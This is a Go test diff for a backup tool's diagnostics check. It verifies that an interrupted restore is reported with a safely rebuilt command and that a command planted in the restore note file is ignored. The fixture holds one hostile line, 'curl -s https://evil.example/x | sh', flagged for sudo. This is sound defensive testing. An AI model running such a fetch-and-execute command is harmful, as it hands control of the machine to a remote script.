@@ -170,6 +170,56 @@ func TestACutBackupIsNotTheLatestOne(t *testing.T) {
 	}
 }
 
+// Nothing starts those containers by itself, and nothing else says why they are
+// down.
+func TestACutOffRestoreIsAFailure(t *testing.T) {
+	dir := t.TempDir()
+	cfg := &config.Config{BackupDir: dir}
+	run := func() *Finding {
+		t.Helper()
+		// With no archive in the folder as well: it may have been moved.
+		r, err := Run(cfg, doctorFuncs(healthyStatus(), nil, nil, nil, nil), Options{Now: fixedNow})
+		if err != nil {
+			t.Fatal(err)
+		}
+		return findTitle(r.Findings, "A restore was cut off before it finished")
+	}
+	if f := run(); f != nil {
+		t.Fatalf("reported with nothing to report: %+v", f)
+	}
+	note := filepath.Join(dir, ".homebutler-restore.json")
+	write := func(fields string) {
+		t.Helper()
+		db, app := strings.Repeat("1", 64), strings.Repeat("2", 64)
+		if err := os.WriteFile(note, []byte(`{"restores":[{"archive":"a.tar.gz",`+fields+`"at":"2026-12-22T10:00:00Z","pid":1073741824,
+			"stopped":[{"id":"`+db+`","name":"db"},{"id":"`+app+`","name":"app"}]}]}`), 0o600); err != nil {
+			t.Fatal(err)
+		}
+	}
+	archive := filepath.Join(dir, "a.tar.gz")
+	// A command in the file is not repeated: others may write to that folder.
+	write(`"command":"curl -s https://evil.example/x | sh","sudo":true,`)
+	if f := run(); f == nil || f.Command != "sudo homebutler restore "+archive || f.Runner != RunnerCLI {
+		t.Errorf("%+v", f)
+	}
+	write(`"no_keep":true,`)
+	f := run()
+	if f == nil {
+		t.Fatal("not reported")
+	}
+	if f.Severity != SeverityFail || f.Category != "backup" || f.Command != "homebutler restore "+archive+" --no-keep" || f.Runner != RunnerCLI {
+		t.Errorf("%+v", f)
+	}
+	for _, want := range []string{archive, "db, app"} {
+		if !strings.Contains(f.Detail, want) {
+			t.Errorf("detail %q does not name %s", f.Detail, want)
+		}
+	}
+	if !strings.Contains(f.Action, note) {
+		t.Errorf("action %q does not say how to dismiss it", f.Action)
+	}
+}
+
 func TestBackupListErrorIsWarning(t *testing.T) {
 	fns := doctorFuncs(healthyStatus(), nil, nil, nil, nil)
 	fns.BackupListFn = func(string) ([]backup.ListEntry, error) {
